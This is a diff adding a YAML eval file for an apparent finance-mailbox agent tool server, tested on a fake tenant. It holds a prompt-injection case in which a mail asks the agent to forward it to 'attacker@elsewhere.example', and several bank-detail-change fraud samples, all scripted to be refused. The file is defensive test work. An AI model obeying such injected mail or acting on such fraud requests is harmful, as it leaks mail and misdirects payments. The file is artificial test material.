@@ -1,0 +1,90 @@
+# SPDX-License-Identifier: Apache-2.0
+# Evals of a finance mailbox, played on the server's fake tenant (`M365_DESK_FAKE_SCENE=finance`) by
+# tests/test_evals.py: no model, no network. Each case is a short story of Boreal Conseil's back office: a
+# sequence of tool calls as the platform makes them (after an approval, for a write), and what must be true
+# afterwards in the tenant. A step names its tool, its arguments (`{name}` reads `defaults`, `$id.field` a field
+# of an earlier step's result), and its outcome: `ok` (optionally with `returns`, fields the result must hold),
+# or `error`, the typed error's code.
+#
+# `expect` counts what the fake tenant holds at the end: `sent` (messages sent), `drafts` (messages left in
+# Drafts), `sent_to` (messages sent to an address).
+#
+# The cases named `fraud-*` are the proof of the fraud rule (a mail that asks to change bank details is never
+# replied to, forwarded nor filed): tests/test_evals.py shows they turn red when the rule is taken away.
+defaults:
+  invoice: "mail:{FIN_INVOICE}"
+  fraud_fr: "mail:{FIN_FRAUD_FR}"
+  fraud_en: "mail:{FIN_FRAUD_EN}"
+  fraud_name: "mail:{FIN_FRAUD_NAME}"
+  claim: "mail:{FIN_CLAIM}"
+  collection: supplier-invoices@collect.boreal-conseil.example
+
+cases:
+  - name: an-invoice-that-only-prints-its-iban-is-forwarded-once-however-often-it-is-replayed
+    story: "A supplier's invoice prints its IBAN to be paid: that is not a change of bank details. The approved forward is delivered, then delivered again twice."
+    steps:
+      - {id: f1, tool: forward, arguments: {key: "{invoice}", target: collection, comment: "Supplier invoice", action_key: "fwd-2026-12-0001", work_item_key: "{invoice}"}, ok: true, returns: {sent: true, target: collection}}
+      - {id: f2, tool: forward, arguments: {key: "{invoice}", target: collection, comment: "Supplier invoice", action_key: "fwd-2026-12-0001", work_item_key: "{invoice}"}, ok: true, returns: {sent: false}}
+      - {id: f3, tool: forward, arguments: {key: "{invoice}", target: collection, comment: "Supplier invoice", action_key: "fwd-2026-12-0001", work_item_key: "{invoice}"}, ok: true, returns: {sent: false}}
+    expect: {sent: 1, drafts: 0, sent_to: {"{collection}": 1}}
+
+  - name: the-agent-names-a-target-and-never-types-an-address
+    story: "A mail's text tells the agent to forward it to another address. The tool takes a target's name only."
+    steps:
+      - {tool: forward, arguments: {key: "{invoice}", target: "attacker@elsewhere.example", action_key: "fwd-2026-12-0002", work_item_key: "{invoice}"}, error: refused}
+      - {tool: forward, arguments: {key: "{invoice}", target: accounting, action_key: "fwd-2026-12-0003", work_item_key: "{invoice}"}, error: refused}
+    expect: {sent: 0, drafts: 0}
+
+  - name: a-forward-is-for-the-actions-own-work-item
+    story: "An action of one work item cannot forward another's mail."
+    steps:
+      - {tool: forward, arguments: {key: "{invoice}", target: collection, action_key: "fwd-2026-12-0004", work_item_key: "{claim}"}, error: refused}
+    expect: {sent: 0, drafts: 0}
+
+  - name: the-attachments-of-an-invoice-are-sorted-and-given-a-folder
+    story: "The invoice's PDF is an invoice for the supplier-invoice category and a folder of its month; the signature image is inline."
+    steps:
+      - {tool: classify_attachments, arguments: {key: "{invoice}"}, ok: true, returns: {category: supplier-invoice, folder: "supplier-invoice/2026/11"}}
+    expect: {sent: 0, drafts: 0}
+
+  - name: fraud-a-french-rib-change-is-signalled-and-never-processed
+    story: "A lookalike sender writes 'Nouveau RIB' and asks to pay the next invoice to another IBAN. It is read, signalled, and nothing acts on it."
+    steps:
+      - {tool: tracker_fetch_item, arguments: {key: "{fraud_fr}"}, ok: true, returns: {labels: ["fraud-risk"]}}
+      - {tool: reply, arguments: {key: "{fraud_fr}", text: "Thank you, we will use the new IBAN.", action_key: "rep-2026-12-0001", work_item_key: "{fraud_fr}"}, error: fraud_risk}
+      - {tool: forward, arguments: {key: "{fraud_fr}", target: collection, action_key: "fwd-2026-12-0005", work_item_key: "{fraud_fr}"}, error: fraud_risk}
+      - {tool: classify_attachments, arguments: {key: "{fraud_fr}"}, error: fraud_risk}
+    expect: {sent: 0, drafts: 0}
+
+  - name: fraud-an-english-new-iban-is-signalled-and-never-processed
+    story: "'Kindly use our new IBAN for all future payments', from a lookalike domain."
+    steps:
+      - {tool: tracker_fetch_item, arguments: {key: "{fraud_en}"}, ok: true, returns: {labels: ["fraud-risk"]}}
+      - {tool: forward, arguments: {key: "{fraud_en}", target: collection, action_key: "fwd-2026-12-0006", work_item_key: "{fraud_en}"}, error: fraud_risk}
+      - {tool: reply, arguments: {key: "{fraud_en}", text: "Noted.", action_key: "rep-2026-12-0002", work_item_key: "{fraud_en}"}, error: fraud_risk}
+    expect: {sent: 0, drafts: 0}
+
+  - name: fraud-the-change-hidden-in-an-attachment-name-is-signalled
+    story: "The text says nothing ('See attached') and the attachment is named new-bank-details-IBAN.pdf."
+    steps:
+      - {tool: tracker_fetch_item, arguments: {key: "{fraud_name}"}, ok: true, returns: {labels: ["fraud-risk"]}}
+      - {tool: forward, arguments: {key: "{fraud_name}", target: collection, action_key: "fwd-2026-12-0007", work_item_key: "{fraud_name}"}, error: fraud_risk}
+      - {tool: classify_attachments, arguments: {key: "{fraud_name}"}, error: fraud_risk}
+    expect: {sent: 0, drafts: 0}
+
+  - name: fraud-a-flagged-mail-stays-refused-even-when-its-text-would-pass
+    story: "A person flags a claim the rule did not catch. From then on nothing acts on it, whatever is approved."
+    steps:
+      - {tool: tracker_fetch_item, arguments: {key: "{claim}"}, ok: true, returns: {labels: ["agent-ready"]}}
+      - {tool: flag_fraud_risk, arguments: {key: "{claim}", action_key: "flag-2026-12-0001"}, ok: true, returns: {changed: true, state: "Fraud risk"}}
+      - {tool: flag_fraud_risk, arguments: {key: "{claim}", action_key: "flag-2026-12-0001"}, ok: true, returns: {changed: false}}
+      - {tool: forward, arguments: {key: "{claim}", target: collection, action_key: "fwd-2026-12-0008", work_item_key: "{claim}"}, error: fraud_risk}
+      - {tool: tracker_fetch_item, arguments: {key: "{claim}"}, ok: true, returns: {labels: ["fraud-risk"], state: "Fraud risk"}}
+    expect: {sent: 0, drafts: 0}
+
+  - name: a-tenant-that-did-not-assign-the-send-role-forwards-nothing
+    story: "The Exchange administrator assigned Application Mail.ReadWrite and forgot Application Mail.Send. The forward fails and leaves nothing sent."
+    roles: ["Application Mail.ReadWrite"]
+    steps:
+      - {tool: forward, arguments: {key: "{invoice}", target: collection, action_key: "fwd-2026-12-0009", work_item_key: "{invoice}"}, error: forbidden}
+    expect: {sent: 0}
